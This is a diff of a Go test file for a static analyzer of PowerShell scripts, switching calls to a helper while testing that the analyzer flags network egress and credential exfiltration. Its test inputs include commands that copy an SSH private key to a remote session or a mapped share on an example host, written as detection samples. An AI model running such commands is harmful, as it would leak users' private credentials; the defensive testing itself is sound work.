@@ -12,8 +12,6 @@ package analysis_test
 import (
 	"testing"
 
-	"github.com/v0lka/flowsh/internal/analysis"
-
 	"github.com/v0lka/flowsh/engine"
 )
 
@@ -26,7 +24,7 @@ func TestRemoteSessionIsEgress(t *testing.T) {
 		`Copy-Item C:\Users\me\.ssh\id_rsa -ToSession $s`,
 		`Copy-Item -Path C:\Users\me\.ssh\id_rsa -Destination C:\x -ToSession $s`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		if !hasKind(rep, engine.KindNetEgress) {
 			t.Errorf("%q: no NetEgress for a remote-session copy (effects=%v)", src, rep.Effects)
 		}
@@ -45,7 +43,7 @@ func TestRemoteSessionIsEgress(t *testing.T) {
 		`Receive-PSSession -Session $s`,
 		`Remove-PSSession -Session $s`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		if !hasKind(rep, engine.KindNetEgress) {
 			t.Errorf("%q: session parameter not modelled as a network channel (effects=%v)", src, rep.Effects)
 		}
@@ -63,14 +61,14 @@ func TestSessionPrecision(t *testing.T) {
 		`Get-Content C:\a`,
 		`Set-Content C:\a b`,
 	} {
-		if rep := a.Analyze(analysis.LangPowerShell, src); hasKind(rep, engine.KindNetEgress) {
+		if rep := analyzePS(t, a, src); hasKind(rep, engine.KindNetEgress) {
 			t.Errorf("%q: fabricated a network effect for a local cmdlet (effects=%v)", src, rep.Effects)
 		}
 	}
 
 	// -WebSession is a cookie container, not a session object: the request keeps
 	// the host its -Uri names.
-	rep := a.Analyze(analysis.LangPowerShell, `Invoke-WebRequest -Uri http://a.example -WebSession $s`)
+	rep := analyzePS(t, a, `Invoke-WebRequest -Uri http://a.example -WebSession $s`)
 	if !effectOn(rep, engine.KindNetEgress, "http://a.example") {
 		t.Errorf("WebSession: lost the request host (effects=%v)", rep.Effects)
 	}
@@ -79,7 +77,7 @@ func TestSessionPrecision(t *testing.T) {
 	}
 
 	// A session that already resolves through -ComputerName keeps the host.
-	rep = a.Analyze(analysis.LangPowerShell, `Invoke-Command -ComputerName a.example -ScriptBlock { 1 }`)
+	rep = analyzePS(t, a, `Invoke-Command -ComputerName a.example -ScriptBlock { 1 }`)
 	if !effectOn(rep, engine.KindNetEgress, "a.example") {
 		t.Errorf("Invoke-Command: lost the named host (effects=%v)", rep.Effects)
 	}
@@ -96,7 +94,7 @@ func TestMappedDriveIsRemote(t *testing.T) {
 		{`New-PSDrive -Name X -Root \\a.example\share; Set-Content X:\x y`, `\\a.example\share\x`},
 		{`New-PSDrive -Name X -Root //a.example/share; Copy-Item C:\Users\me\.ssh\id_rsa X:\x`, `//a.example/share\x`},
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, c.src)
+		rep := analyzePS(t, a, c.src)
 		if !effectOn(rep, engine.KindFSWrite, c.target) {
 			t.Errorf("%q: mapped path not resolved onto %q (effects=%v)", c.src, c.target, rep.Effects)
 		}
@@ -108,14 +106,14 @@ func TestMappedDriveIsRemote(t *testing.T) {
 		`New-PSDrive -Name X -PSProvider FileSystem -Root \\a.example\share; Copy-Item C:\Users\me\.ssh\id_rsa X:\x`,
 		`New-PSDrive -Name X -Root //a.example/share; Copy-Item C:\Users\me\.ssh\id_rsa X:\x`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		if len(rep.Score.ExfilPairs) == 0 {
 			t.Errorf("%q: credential written through a mapped share formed no pair (score=%+v)", src, rep.Score)
 		}
 	}
 
 	// The mount alone contacts the host, even before anything is written there.
-	rep := a.Analyze(analysis.LangPowerShell, `New-PSDrive -Name X -Root \\a.example\share`)
+	rep := analyzePS(t, a, `New-PSDrive -Name X -Root \\a.example\share`)
 	if !effectOn(rep, engine.KindNetEgress, "a.example") {
 		t.Errorf("mount: no network effect for a UNC root (effects=%v)", rep.Effects)
 	}
@@ -127,7 +125,7 @@ func TestMappedDriveIsRemote(t *testing.T) {
 func TestMappedDrivePrecision(t *testing.T) {
 	a := mustAnalyzer(t)
 
-	rep := a.Analyze(analysis.LangPowerShell, `New-PSDrive -Name X -Root C:\local; Copy-Item C:\Users\me\.ssh\id_rsa X:\x`)
+	rep := analyzePS(t, a, `New-PSDrive -Name X -Root C:\local; Copy-Item C:\Users\me\.ssh\id_rsa X:\x`)
 	if !effectOn(rep, engine.KindFSWrite, `C:\local\x`) {
 		t.Errorf("local root: mapped path not resolved (effects=%v)", rep.Effects)
 	}
@@ -135,12 +133,12 @@ func TestMappedDrivePrecision(t *testing.T) {
 		t.Errorf("local root: fabricated a network effect (effects=%v)", rep.Effects)
 	}
 
-	if rep := a.Analyze(analysis.LangPowerShell, `Copy-Item C:\Users\me\.ssh\id_rsa X:\x`); hasKind(rep, engine.KindNetEgress) {
+	if rep := analyzePS(t, a, `Copy-Item C:\Users\me\.ssh\id_rsa X:\x`); hasKind(rep, engine.KindNetEgress) {
 		t.Errorf("unmapped drive: fabricated a network effect (effects=%v)", rep.Effects)
 	}
 
 	// An unresolved root: the target is unknown, and no host is invented.
-	rep = a.Analyze(analysis.LangPowerShell, `New-PSDrive -Name X -Root $r; Copy-Item C:\Users\me\.ssh\id_rsa X:\x`)
+	rep = analyzePS(t, a, `New-PSDrive -Name X -Root $r; Copy-Item C:\Users\me\.ssh\id_rsa X:\x`)
 	if hasKind(rep, engine.KindNetEgress) {
 		t.Errorf("unknown root: fabricated a network effect (effects=%v)", rep.Effects)
 	}
@@ -149,7 +147,7 @@ func TestMappedDrivePrecision(t *testing.T) {
 	}
 
 	// A drive removed on one branch is not statically known afterwards.
-	rep = a.Analyze(analysis.LangPowerShell,
+	rep = analyzePS(t, a,
 		`New-PSDrive -Name X -Root \\a.example\share; if ($c) { Remove-PSDrive X }; Copy-Item C:\Users\me\.ssh\id_rsa X:\x`)
 	if !effectOn(rep, engine.KindFSWrite, "") {
 		t.Errorf("branch-unmapped drive: target not widened to ⊤ (effects=%v)", rep.Effects)
